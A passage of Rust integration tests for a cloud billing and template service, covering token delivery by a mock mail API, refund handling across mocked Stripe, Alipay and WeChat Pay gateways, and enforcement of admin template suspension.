+        use std::sync::Mutex;
+
+        let inbox: Arc<Mutex<Vec<serde_json::Value>>> = Arc::new(Mutex::new(Vec::new()));
+        let inbox_ref = inbox.clone();
+
+        let mock_mail = Router::new().route(
+            "/mail/emails",
+            axum_post(
+                move |headers: axum::http::HeaderMap, Json(body): Json<serde_json::Value>| {
+                    let inbox_store = inbox_ref.clone();
+                    async move {
+                        assert_eq!(
+                            headers.get("Authorization").and_then(|v| v.to_str().ok()),
+                            Some("Bearer re_mock_secret_key")
+                        );
+                        inbox_store.lock().unwrap().push(body);
+                        Json(serde_json::json!({ "id": "mail_mock_01" }))
+                    }
+                },
+            ),
+        );
+
+        let mail_listener = TcpListener::bind("127.0.0.1:0").await.unwrap();
+        let mail_addr = mail_listener.local_addr().unwrap();
+        let mail_srv = tokio::spawn(async move {
+            let _ = axum::serve(mail_listener, mock_mail).await;
+        });
+
+        let dir = TempDir::new("mail-zero-leak");
+        let db = CloudDb::open(&dir.0.join("cloud.sqlite")).unwrap();
+        let state = CloudState::new(
+            db,
+            dir.0.join("storage"),
+            "bill_sec".into(),
+            "internal_sec".into(),
+            "cdn_sec".into(),
+            "admin_sec".into(),
+        )
+        .unwrap()
+        .with_mail_api_config(
+            Some(format!("http://{mail_addr}/mail")),
+            Some("re_mock_secret_key".into()),
+            Some("auth@wpmmcc.dev".into()),
+        )
+        .with_expose_dev_tokens(false);
+        let (base, handle) = spawn_cloud_with_state(state).await;
+        let client = reqwest::Client::builder().no_proxy().build().unwrap();
+
+        let (_uid, tok) = register_and_pay(&client, &base, "zeroleak@mail.test", false).await;
+
+        // 1. Request email verify -> verify_token MUST be null in HTTP response, delivered via email API
+        let req_ver: serde_json::Value = client
+            .post(format!("{base}/v1/auth/request-email-verify"))
+            .bearer_auth(&tok)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(req_ver["ok"], true);
+        assert!(req_ver["verify_token"].is_null());
+
+        let mail1 = {
+            let guard = inbox.lock().unwrap();
+            assert_eq!(guard.len(), 1);
+            guard[0].clone()
+        };
+        assert_eq!(mail1["from"], "auth@wpmmcc.dev");
+        assert_eq!(mail1["to"], serde_json::json!(["zeroleak@mail.test"]));
+        assert_eq!(mail1["tags"][0]["name"], "category");
+        assert_eq!(mail1["tags"][0]["value"], "email_verify");
+        let html1 = mail1["html"].as_str().unwrap();
+        let emv_re = regex::Regex::new(r"emv_[0-9a-f]{32}").unwrap();
+        let verify_token = emv_re.find(html1).expect("emv token in html").as_str().to_string();
+
+        let ver_resp: serde_json::Value = client
+            .post(format!("{base}/v1/auth/verify-email"))
+            .json(&serde_json::json!({ "token": verify_token }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(ver_resp["email_verified"], true);
+
+        // 2. Password reset request -> reset_token MUST be null in HTTP response, delivered via email API
+        let reset_req: serde_json::Value = client
+            .post(format!("{base}/v1/auth/password-reset/request"))
+            .json(&serde_json::json!({ "email": "zeroleak@mail.test" }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(reset_req["ok"], true);
+        assert!(reset_req["reset_token"].is_null());
+
+        let mail2 = {
+            let guard = inbox.lock().unwrap();
+            assert_eq!(guard.len(), 2);
+            guard[1].clone()
+        };
+        assert_eq!(mail2["tags"][0]["value"], "password_reset");
+        let html2 = mail2["html"].as_str().unwrap();
+        let pwr_re = regex::Regex::new(r"pwr_[0-9a-f]{32}").unwrap();
+        let reset_token = pwr_re.find(html2).expect("pwr token in html").as_str().to_string();
+
+        let conf = client
+            .post(format!("{base}/v1/auth/password-reset/confirm"))
+            .json(&serde_json::json!({
+                "token": reset_token,
+                "new_password": "brand_new_password_2026"
+            }))
+            .send()
+            .await
+            .unwrap();
+        assert!(conf.status().is_success());
+
+        // Old password rejected, new password accepted
+        let old_login = client
+            .post(format!("{base}/v1/auth/login"))
+            .json(&serde_json::json!({
+                "email": "zeroleak@mail.test",
+                "password": "password123"
+            }))
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(old_login.status(), StatusCode::UNAUTHORIZED);
+
+        let new_login = client
+            .post(format!("{base}/v1/auth/login"))
+            .json(&serde_json::json!({
+                "email": "zeroleak@mail.test",
+                "password": "brand_new_password_2026"
+            }))
+            .send()
+            .await
+            .unwrap();
+        assert!(new_login.status().is_success());
+
+        handle.abort();
+        mail_srv.abort();
+    }
+
+    async fn settle_order_internal(
+        client: &reqwest::Client,
+        base: &str,
+        order_id: &str,
+        trade_no: Option<&str>,
+    ) {
+        let payload = serde_json::json!({
+            "order_id": order_id,
+            "provider_trade_no": trade_no
+        });
+        let body = serde_json::to_vec(&payload).unwrap();
+        let sig = sign_hmac_b64("bill_sec", &body);
+        let r = client
+            .post(format!("{base}/v1/billing/webhook"))
+            .header("X-Billing-Signature", sig)
+            .header("Content-Type", "application/json")
+            .body(body)
+            .send()
+            .await
+            .unwrap();
+        assert!(r.status().is_success());
+    }
+
+    async fn report_relay_usage(
+        client: &reqwest::Client,
+        base: &str,
+        event_id: &str,
+        user_id: &str,
+        bytes: i64,
+    ) {
+        let body = serde_json::to_vec(&serde_json::json!({
+            "reports": [{
+                "event_id": event_id,
+                "user_id": user_id,
+                "shared_project_id": "shr_test",
+                "bytes": bytes
+            }]
+        }))
+        .unwrap();
+        let sig = sign_hmac_b64("internal_sec", &body);
+        let r = client
+            .post(format!("{base}/v1/internal/relay/usage"))
+            .header("X-Relay-Signature", sig)
+            .header("Content-Type", "application/json")
+            .body(body)
+            .send()
+            .await
+            .unwrap();
+        assert!(r.status().is_success());
+    }
+
+    #[tokio::test]
+    async fn iss14_stacked_memberships_and_admin_comp_preserve_other_grants_on_refund() {
+        let (_dir, _state, base, handle) = spawn_cloud("iss14-membership").await;
+        let client = reqwest::Client::builder().no_proxy().build().unwrap();
+
+        let (uid, tok) = register_and_pay(&client, &base, "stack@ent.test", false).await;
+
+        // Buy Annual Membership Order A (365d) and Order B (365d) under local sandbox provider
+        let chk_a: serde_json::Value = client
+            .post(format!("{base}/v1/billing/checkout"))
+            .bearer_auth(&tok)
+            .json(&serde_json::json!({
+                "sku": "membership_annual_15usd",
+                "provider": "sandbox"
+            }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        let ord_a = chk_a["order_id"].as_str().unwrap().to_string();
+        settle_order_internal(&client, &base, &ord_a, None).await;
+
+        let chk_b: serde_json::Value = client
+            .post(format!("{base}/v1/billing/checkout"))
+            .bearer_auth(&tok)
+            .json(&serde_json::json!({
+                "sku": "membership_annual_15usd",
+                "provider": "sandbox"
+            }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        let ord_b = chk_b["order_id"].as_str().unwrap().to_string();
+        settle_order_internal(&client, &base, &ord_b, None).await;
+
+        // Admin grants 30 comp days
+        let comp = client
+            .post(format!("{base}/v1/admin/users/{uid}/membership-grant"))
+            .header("X-Admin-Secret", "admin_sec")
+            .json(&serde_json::json!({ "days": 30, "reason": "loyalty comp" }))
+            .send()
+            .await
+            .unwrap();
+        assert!(comp.status().is_success());
+
+        let me_all: serde_json::Value = client
+            .get(format!("{base}/v1/me"))
+            .bearer_auth(&tok)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(me_all["is_paid_member"], true);
+        let exp_all = chrono::DateTime::parse_from_rfc3339(
+            me_all["membership_expires_at"].as_str().unwrap(),
+        )
+        .unwrap()
+        .with_timezone(&Utc);
+        let days_all = (exp_all - Utc::now()).num_days();
+        assert!(
+            (758..=761).contains(&days_all),
+            "expected ~760 stacked days (365+365+30), got {days_all}"
+        );
+
+        // Refund Order A -> Order B (365d) + Admin comp (30d) MUST remain active (~395d)!
+        let ref_a: serde_json::Value = client
+            .post(format!("{base}/v1/admin/orders/{ord_a}/refund"))
+            .header("X-Admin-Secret", "admin_sec")
+            .json(&serde_json::json!({ "reason": "refund order A only" }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(ref_a["status"], "refunded");
+        assert_eq!(ref_a["refund_channel_status"], "sandbox_ledger_only");
+
+        let me_after_a: serde_json::Value = client
+            .get(format!("{base}/v1/me"))
+            .bearer_auth(&tok)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(me_after_a["is_paid_member"], true);
+        let exp_after_a = chrono::DateTime::parse_from_rfc3339(
+            me_after_a["membership_expires_at"].as_str().unwrap(),
+        )
+        .unwrap()
+        .with_timezone(&Utc);
+        let days_after_a = (exp_after_a - Utc::now()).num_days();
+        assert!(
+            (393..=396).contains(&days_after_a),
+            "expected ~395 remaining days (365+30), got {days_after_a}"
+        );
+
+        // Refunding Order A a second time is strictly idempotent
+        let ref_a2: serde_json::Value = client
+            .post(format!("{base}/v1/admin/orders/{ord_a}/refund"))
+            .header("X-Admin-Secret", "admin_sec")
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(ref_a2["refunded"], false);
+
+        // Refund Order B -> Admin comp (30d) STILL remains active!
+        let ref_b = client
+            .post(format!("{base}/v1/admin/orders/{ord_b}/refund"))
+            .header("X-Admin-Secret", "admin_sec")
+            .send()
+            .await
+            .unwrap();
+        assert!(ref_b.status().is_success());
+
+        let me_after_b: serde_json::Value = client
+            .get(format!("{base}/v1/me"))
+            .bearer_auth(&tok)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(me_after_b["is_paid_member"], true);
+        let exp_after_b = chrono::DateTime::parse_from_rfc3339(
+            me_after_b["membership_expires_at"].as_str().unwrap(),
+        )
+        .unwrap()
+        .with_timezone(&Utc);
+        let days_after_b = (exp_after_b - Utc::now()).num_days();
+        assert!(
+            (28..=31).contains(&days_after_b),
+            "expected ~30 remaining admin comp days, got {days_after_b}"
+        );
+
+        handle.abort();
+    }
+
+    #[tokio::test]
+    async fn iss14_fifo_topup_batches_revoke_only_refunded_order_remaining_bytes() {
+        let (_dir, _state, base, handle) = spawn_cloud("iss14-topup-fifo").await;
+        let client = reqwest::Client::builder().no_proxy().build().unwrap();
+
+        let (uid, tok) = register_and_pay(&client, &base, "fifo@ent.test", true).await;
+
+        // 1. Spend all included quota (1 TiB)
+        report_relay_usage(&client, &base, "ev_inc_drain", &uid, db::ONE_TB_BYTES).await;
+
+        // 2. Buy Top-up Order A (1 TiB) under sandbox provider
+        let chk_a: serde_json::Value = client
+            .post(format!("{base}/v1/billing/checkout"))
+            .bearer_auth(&tok)
+            .json(&serde_json::json!({
+                "sku": "relay_topup_1tb_3usd",
+                "provider": "sandbox"
+            }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        let ord_a = chk_a["order_id"].as_str().unwrap().to_string();
+        settle_order_internal(&client, &base, &ord_a, None).await;
+
+        // 3. Consume 0.6 TiB from Order A (A now has 0.4 TiB remaining, 0.6 TiB consumed)
+        let six_tenths = (db::ONE_TB_BYTES * 6) / 10;
+        let four_tenths = db::ONE_TB_BYTES - six_tenths;
+        report_relay_usage(&client, &base, "ev_topup_a_use", &uid, six_tenths).await;
+
+        // 4. Buy Top-up Order B (1 TiB) -> total topup remaining MUST be 1.4 TiB
+        let chk_b: serde_json::Value = client
+            .post(format!("{base}/v1/billing/checkout"))
+            .bearer_auth(&tok)
+            .json(&serde_json::json!({
+                "sku": "relay_topup_1tb_3usd",
+                "provider": "sandbox"
+            }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        let ord_b = chk_b["order_id"].as_str().unwrap().to_string();
+        settle_order_internal(&client, &base, &ord_b, None).await;
+
+        let me_before: serde_json::Value = client
+            .get(format!("{base}/v1/me"))
+            .bearer_auth(&tok)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(me_before["relay_included_bytes"], 0);
+        assert_eq!(
+            me_before["relay_topup_bytes"].as_i64().unwrap(),
+            four_tenths + db::ONE_TB_BYTES
+        );
+
+        // 5. Refund Order A -> ONLY A's remaining 0.4 TiB is revoked; B's FULL 1.0 TiB remains untouched!
+        let ref_a: serde_json::Value = client
+            .post(format!("{base}/v1/admin/orders/{ord_a}/refund"))
+            .header("X-Admin-Secret", "admin_sec")
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(ref_a["refunded"], true);
+        assert_eq!(ref_a["status"], "refunded");
+
+        let me_after: serde_json::Value = client
+            .get(format!("{base}/v1/me"))
+            .bearer_auth(&tok)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(
+            me_after["relay_topup_bytes"].as_i64().unwrap(),
+            db::ONE_TB_BYTES,
+            "Order B's full 1 TiB MUST stay untouched after refunding partially-used Order A"
+        );
+
+        // 6. Double-refunding Order A is idempotent and does NOT double-deduct from B
+        let ref_a_dup: serde_json::Value = client
+            .post(format!("{base}/v1/admin/orders/{ord_a}/refund"))
+            .header("X-Admin-Secret", "admin_sec")
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(ref_a_dup["refunded"], false);
+
+        let me_dup: serde_json::Value = client
+            .get(format!("{base}/v1/me"))
+            .bearer_auth(&tok)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(me_dup["relay_topup_bytes"].as_i64().unwrap(), db::ONE_TB_BYTES);
+
+        handle.abort();
+    }
+
+    #[tokio::test]
+    async fn iss13_upstream_refund_state_machine_handles_failure_pending_webhook_success_and_sandbox() {
+        use crate::payment_providers::test_keys::{
+            MERCHANT_PKCS8_PRIV, MERCHANT_SPKI_PUB, PLATFORM_PKCS8_PRIV, PLATFORM_SPKI_PUB,
+        };
+        use axum::routing::post as axum_post;
+        use std::sync::atomic::{AtomicU8, Ordering};
+
+        // 0 = return 500 error, 1 = return pending, 2 = return succeeded
+        let stripe_mode = Arc::new(AtomicU8::new(0));
+        let stripe_mode_ref = stripe_mode.clone();
+        let api_v3_key = "wpmmcc_wechat_v3_key_32bytes_ok!";
+
+        let mock_upstream = Router::new()
+            .route(
+                "/v1/checkout/sessions",
+                axum_post(|| async {
+                    Json(serde_json::json!({
+                        "id": "cs_ref_01",
+                        "url": "https://checkout.stripe.com/pay/cs_ref_01"
+                    }))
+                }),
+            )
+            .route(
+                "/v1/refunds",
+                axum_post(move |headers: axum::http::HeaderMap, body: String| {
+                    let mode = stripe_mode_ref.load(Ordering::SeqCst);
+                    async move {
+                        assert!(
+                            headers
+                                .get("Idempotency-Key")
+                                .and_then(|v| v.to_str().ok())
+                                .is_some_and(|k| k.starts_with("ref_ord_"))
+                        );
+                        assert!(body.contains("payment_intent=pi_ref_01"));
+                        match mode {
+                            0 => (
+                                StatusCode::INTERNAL_SERVER_ERROR,
+                                Json(serde_json::json!({ "error": { "message": "gateway down" } })),
+                            ),
+                            1 => (
+                                StatusCode::OK,
+                                Json(serde_json::json!({
+                                    "id": "re_stripe_pending_01",
+                                    "status": "pending"
+                                })),
+                            ),
+                            _ => (
+                                StatusCode::OK,
+                                Json(serde_json::json!({
+                                    "id": "re_stripe_ok_01",
+                                    "status": "succeeded"
+                                })),
+                            ),
+                        }
+                    }
+                }),
+            )
+            .route(
+                "/alipay/gateway.do",
+                axum_post(|body: String| async move {
+                    let params = parse_form_urlencoded(&body);
+                    let method = params.get("method").map(String::as_str).unwrap_or("");
+                    let sign = params.get("sign").cloned().unwrap_or_default();
+                    let content = params
+                        .iter()
+                        .filter(|(k, v)| k.as_str() != "sign" && !v.is_empty())
+                        .map(|(k, v)| format!("{k}={v}"))
+                        .collect::<Vec<_>>()
+                        .join("&");
+                    payment_providers::rsa_sha256_verify_b64(
+                        MERCHANT_SPKI_PUB,
+                        content.as_bytes(),
+                        &sign,
+                    )
+                    .expect("Alipay RSA2 signature verified");
+                    let biz: serde_json::Value =
+                        serde_json::from_str(params.get("biz_content").unwrap()).unwrap();
+                    if method == "alipay.trade.precreate" {
+                        Json(serde_json::json!({
+                            "alipay_trade_precreate_response": {
+                                "code": "10000",
+                                "qr_code": "https://qr.alipay.com/mock"
+                            }
+                        }))
+                    } else {
+                        assert_eq!(method, "alipay.trade.refund");
+                        assert!(biz["out_request_no"].as_str().unwrap().starts_with("ref_ord_"));
+                        Json(serde_json::json!({
+                            "alipay_trade_refund_response": {
+                                "code": "10000",
+                                "msg": "Success",
+                                "fund_change": "Y",
+                                "trade_no": "ali_refund_202601"
+                            }
+                        }))
+                    }
+                }),
+            )
+            .route(
+                "/v3/pay/transactions/native",
+                axum_post(|| async {
+                    Json(serde_json::json!({ "code_url": "weixin://wxpay/mock" }))
+                }),
+            )
+            .route(
+                "/v3/refund/domestic/refunds",
+                axum_post(|headers: axum::http::HeaderMap, body: String| async move {
+                    let auth = headers
+                        .get("Authorization")
+                        .and_then(|v| v.to_str().ok())
+                        .unwrap_or("");
+                    let rest = auth
+                        .strip_prefix("WECHATPAY2-SHA256-RSA2048 ")
+                        .expect("WeChat RSA2048 auth");
+                    let mut kv = std::collections::BTreeMap::new();
+                    for part in rest.split(',') {
+                        if let Some((k, v)) = part.trim().split_once('=') {
+                            kv.insert(k.trim().to_string(), v.trim().trim_matches('"').to_string());
+                        }
+                    }
+                    let canonical = format!(
+                        "POST\n/v3/refund/domestic/refunds\n{}\n{}\n{body}\n",
+                        kv["timestamp"], kv["nonce_str"]
+                    );
+                    payment_providers::rsa_sha256_verify_b64(
+                        MERCHANT_SPKI_PUB,
+                        canonical.as_bytes(),
+                        &kv["signature"],
+                    )
+                    .expect("WeChat refund RSA2048 signature verified");
+                    let val: serde_json::Value = serde_json::from_str(&body).unwrap();
+                    assert_eq!(val["amount"]["currency"], "CNY");
+                    Json(serde_json::json!({
+                        "refund_id": "503000099920261130",
+                        "out_refund_no": val["out_refund_no"],
+                        "status": "PROCESSING"
+                    }))
+                }),
+            );
+
+        let gw_listener = TcpListener::bind("127.0.0.1:0").await.unwrap();
+        let gw_addr = gw_listener.local_addr().unwrap();
+        let gw_srv = tokio::spawn(async move {
+            let _ = axum::serve(gw_listener, mock_upstream).await;
+        });
+
+        let dir = TempDir::new("iss13-refund-sm");
+        let db = CloudDb::open(&dir.0.join("cloud.sqlite")).unwrap();
+        let state = CloudState::new(
+            db,
+            dir.0.join("storage"),
+            "bill_sec".into(),
+            "internal_sec".into(),
+            "cdn_sec".into(),
+            "admin_sec".into(),
+        )
+        .unwrap()
+        .with_stripe_config(
+            Some("sk_test_refund".into()),
+            Some(format!("http://{gw_addr}")),
+        )
+        .with_alipay_rsa2_config(
+            Some(format!("http://{gw_addr}/alipay/gateway.do")),
+            Some("2026000199998888".into()),
+            Some(MERCHANT_PKCS8_PRIV.into()),
+            Some(PLATFORM_SPKI_PUB.into()),
+            None,
+        )
+        .with_wechat_pay_v3_config(
+            Some(format!("http://{gw_addr}")),
+            Some("1900009999".into()),
+            Some("wx9999888877776666".into()),
+            Some("SER_REF_01".into()),
+            Some(api_v3_key.into()),
+            Some(MERCHANT_PKCS8_PRIV.into()),
+            Some(PLATFORM_SPKI_PUB.into()),
+            None,
+        );
+        let (base, handle) = spawn_cloud_with_state(state).await;
+        let client = reqwest::Client::builder().no_proxy().build().unwrap();
+
+        let (_uid, tok) = register_and_pay(&client, &base, "refundsm@pay.test", false).await;
+
+        // 1. Create & pay Stripe order with provider_trade_no = pi_ref_01
+        let stripe_chk: serde_json::Value = client
+            .post(format!("{base}/v1/billing/checkout"))
+            .bearer_auth(&tok)
+            .json(&serde_json::json!({ "sku": "membership_annual_15usd", "provider": "stripe" }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        let stripe_ord = stripe_chk["order_id"].as_str().unwrap().to_string();
+        settle_order_internal(&client, &base, &stripe_ord, Some("pi_ref_01")).await;
+
+        // 1a. Upstream Stripe returns 500 -> Admin gets 502, order stays `paid`, entitlement NOT revoked!
+        let fail_resp = client
+            .post(format!("{base}/v1/admin/orders/{stripe_ord}/refund"))
+            .header("X-Admin-Secret", "admin_sec")
+            .json(&serde_json::json!({ "reason": "test failure" }))
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(fail_resp.status(), StatusCode::BAD_GATEWAY);
+        let fail_json: serde_json::Value = fail_resp.json().await.unwrap();
+        assert_eq!(fail_json["order_status"], "paid");
+        assert_eq!(fail_json["refund_channel_status"], "failed");
+        assert_eq!(fail_json["refund_request_id"], format!("ref_{stripe_ord}"));
+
+        let me_still_paid: serde_json::Value = client
+            .get(format!("{base}/v1/me"))
+            .bearer_auth(&tok)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(me_still_paid["is_paid_member"], true);
+
+        // 1b. Upstream Stripe returns `pending` -> Admin gets 202, order moves to `refund_pending`, membership still active until confirmed
+        stripe_mode.store(1, Ordering::SeqCst);
+        let pend_resp = client
+            .post(format!("{base}/v1/admin/orders/{stripe_ord}/refund"))
+            .header("X-Admin-Secret", "admin_sec")
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(pend_resp.status(), StatusCode::ACCEPTED);
+        let pend_json: serde_json::Value = pend_resp.json().await.unwrap();
+        assert_eq!(pend_json["status"], "refund_pending");
+        assert_eq!(pend_json["refund_channel_status"], "pending");
+        assert_eq!(pend_json["refund_provider_id"], "re_stripe_pending_01");
+
+        let me_pending: serde_json::Value = client
+            .get(format!("{base}/v1/me"))
+            .bearer_auth(&tok)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(me_pending["is_paid_member"], true);
+
+        // 1c. Stripe async `refund.updated` (`succeeded`) finalizes `refund_pending` -> `refunded` + revokes membership!
+        let now_ts = Utc::now().timestamp();
+        let ref_upd_body = serde_json::to_vec(&serde_json::json!({
+            "id": "evt_ref_upd_01",
+            "type": "refund.updated",
+            "data": {
+                "object": {
+                    "id": "re_stripe_pending_01",
+                    "status": "succeeded",
+                    "payment_intent": "pi_ref_01"
+                }
+            }
+        }))
+        .unwrap();
+        let wh_ok = client
+            .post(format!("{base}/v1/billing/webhook/stripe"))
+            .header(
+                "Stripe-Signature",
+                stripe_sign_header("bill_sec", now_ts, &ref_upd_body),
+            )
+            .header("Content-Type", "application/json")
+            .body(ref_upd_body)
+            .send()
+            .await
+            .unwrap();
+        assert!(wh_ok.status().is_success());
+
+        let me_revoked: serde_json::Value = client
+            .get(format!("{base}/v1/me"))
+            .bearer_auth(&tok)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(me_revoked["is_paid_member"], false);
+
+        // 2. Immediate Success via Alipay RSA2 refund
+        let ali_chk: serde_json::Value = client
+            .post(format!("{base}/v1/billing/checkout"))
+            .bearer_auth(&tok)
+            .json(&serde_json::json!({ "sku": "membership_annual_15usd", "provider": "alipay" }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        let ali_ord = ali_chk["order_id"].as_str().unwrap().to_string();
+        settle_order_internal(&client, &base, &ali_ord, Some("ali_trade_01")).await;
+
+        let ali_ref_resp = client
+            .post(format!("{base}/v1/admin/orders/{ali_ord}/refund"))
+            .header("X-Admin-Secret", "admin_sec")
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(ali_ref_resp.status(), StatusCode::OK);
+        let ali_ref_json: serde_json::Value = ali_ref_resp.json().await.unwrap();
+        assert_eq!(ali_ref_json["status"], "refunded");
+        assert_eq!(ali_ref_json["refund_channel_status"], "succeeded");
+        assert_eq!(ali_ref_json["refund_provider_id"], "ali_refund_202601");
+
+        // 3. WeChat Pay v3 PROCESSING -> encrypted REFUND.SUCCESS webhook confirmation
+        let wx_chk: serde_json::Value = client
+            .post(format!("{base}/v1/billing/checkout"))
+            .bearer_auth(&tok)
+            .json(&serde_json::json!({ "sku": "membership_annual_15usd", "provider": "wechat_pay" }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        let wx_ord = wx_chk["order_id"].as_str().unwrap().to_string();
+        settle_order_internal(&client, &base, &wx_ord, Some("wx_tx_01")).await;
+
+        let wx_ref_resp = client
+            .post(format!("{base}/v1/admin/orders/{wx_ord}/refund"))
+            .header("X-Admin-Secret", "admin_sec")
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(wx_ref_resp.status(), StatusCode::ACCEPTED);
+        let wx_ref_json: serde_json::Value = wx_ref_resp.json().await.unwrap();
+        assert_eq!(wx_ref_json["status"], "refund_pending");
+
+        // Deliver encrypted WeChat v3 REFUND.SUCCESS webhook
+        let wx_ref_plain = serde_json::to_vec(&serde_json::json!({
+            "out_trade_no": wx_ord,
+            "out_refund_no": format!("ref_{wx_ord}"),
+            "refund_id": "503000099920261130",
+            "refund_status": "SUCCESS"
+        }))
+        .unwrap();
+        let wx_ct = payment_providers::wechat_aead_aes_256_gcm_encrypt(
+            api_v3_key,
+            "refnonce1234",
+            "refund",
+            &wx_ref_plain,
+        )
+        .unwrap();
+        let wx_ref_env = serde_json::to_vec(&serde_json::json!({
+            "id": "EV-WX-REF-01",
+            "event_type": "REFUND.SUCCESS",
+            "resource": {
+                "algorithm": "AEAD_AES_256_GCM",
+                "ciphertext": wx_ct,
+                "associated_data": "refund",
+                "nonce": "refnonce1234"
+            }
+        }))
+        .unwrap();
+        let mut wx_ref_msg = format!("{now_ts}\nrefhdrnonce\n").into_bytes();
+        wx_ref_msg.extend_from_slice(&wx_ref_env);
+        wx_ref_msg.push(b'\n');
+        let wx_ref_sig =
+            payment_providers::rsa_sha256_sign_b64(PLATFORM_PKCS8_PRIV, &wx_ref_msg).unwrap();
+        let wx_wh_done = client
+            .post(format!("{base}/v1/billing/webhook/wechat"))
+            .header("Wechatpay-Timestamp", now_ts.to_string())
+            .header("Wechatpay-Nonce", "refhdrnonce")
+            .header("Wechatpay-Signature", wx_ref_sig)
+            .header("Content-Type", "application/json")
+            .body(wx_ref_env)
+            .send()
+            .await
+            .unwrap();
+        assert!(wx_wh_done.status().is_success());
+
+        let me_final: serde_json::Value = client
+            .get(format!("{base}/v1/me"))
+            .bearer_auth(&tok)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(me_final["is_paid_member"], false);
+
+        // 4. Sandbox order explicitly reports `sandbox_ledger_only`
+        let sb_chk: serde_json::Value = client
+            .post(format!("{base}/v1/billing/checkout"))
+            .bearer_auth(&tok)
+            .json(&serde_json::json!({ "sku": "membership_annual_15usd", "provider": "sandbox" }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        let sb_ord = sb_chk["order_id"].as_str().unwrap().to_string();
+        settle_order_internal(&client, &base, &sb_ord, None).await;
+        let sb_ref: serde_json::Value = client
+            .post(format!("{base}/v1/admin/orders/{sb_ord}/refund"))
+            .header("X-Admin-Secret", "admin_sec")
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(sb_ref["status"], "refunded");
+        assert_eq!(sb_ref["refund_channel_status"], "sandbox_ledger_only");
+
+        handle.abort();
+        gw_srv.abort();
+    }
+
+    #[tokio::test]
+    async fn iss15_admin_suspended_template_blocks_author_publish_until_admin_unsuspends() {
+        let (_dir, _state, base, handle) = spawn_cloud("iss15-suspend-lock").await;
+        let client = reqwest::Client::builder().no_proxy().build().unwrap();
+
+        let (_uid, tok) = register_and_pay(&client, &base, "author@iss15.test", true).await;
+        let pkg_v1 = make_spec_tplpkg("web", vec![("scaffold/README.md", b"v1")]);
+        let pub_r: serde_json::Value = client
+            .post(format!("{base}/v1/templates"))
+            .bearer_auth(&tok)
+            .json(&serde_json::json!({
+                "slug": "locked-tpl",
+                "name": "Locked Template",
+                "profile": "web",
+                "visibility": "free_public",
+                "version": "1.0.0",
+                "tplpkg_b64": B64.encode(&pkg_v1)
+            }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        let tpl_id = pub_r["template_id"].as_str().unwrap().to_string();
+
+        // Admin suspends template
+        let susp = client
+            .post(format!("{base}/v1/admin/templates/{tpl_id}/suspend"))
+            .header("X-Admin-Secret", "admin_sec")
+            .send()
+            .await
+            .unwrap();
+        assert!(susp.status().is_success());
+
+        // Author CANNOT self-unban by publishing a clean new version -> MUST get 403 Forbidden!
+        let pkg_v2 = make_spec_tplpkg("web", vec![("scaffold/README.md", b"v2 clean")]);
+        let author_bypass = client
+            .post(format!("{base}/v1/templates/{tpl_id}/versions"))
+            .bearer_auth(&tok)
+            .json(&serde_json::json!({
+                "version": "1.1.0",
+                "changelog": "trying to bypass suspend",
+                "tplpkg_b64": B64.encode(&pkg_v2)
+            }))
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(author_bypass.status(), StatusCode::FORBIDDEN);
+
+        // Unauthorized caller cannot unsuspend
+        let bad_unsusp = client
+            .post(format!("{base}/v1/admin/templates/{tpl_id}/unsuspend"))
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(bad_unsusp.status(), StatusCode::UNAUTHORIZED);
+
+        // Admin unsuspends template -> status active + audit log `admin.template.unsuspend`
+        let unsusp: serde_json::Value = client
+            .post(format!("{base}/v1/admin/templates/{tpl_id}/unsuspend"))
+            .header("X-Admin-Secret", "admin_sec")
+            .header("X-Admin-Actor", "trust-safety-1")
+            .json(&serde_json::json!({ "reason": "appeal approved" }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(unsusp["ok"], true);
+        assert_eq!(unsusp["status"], "active");
+
+        let logs: serde_json::Value = client
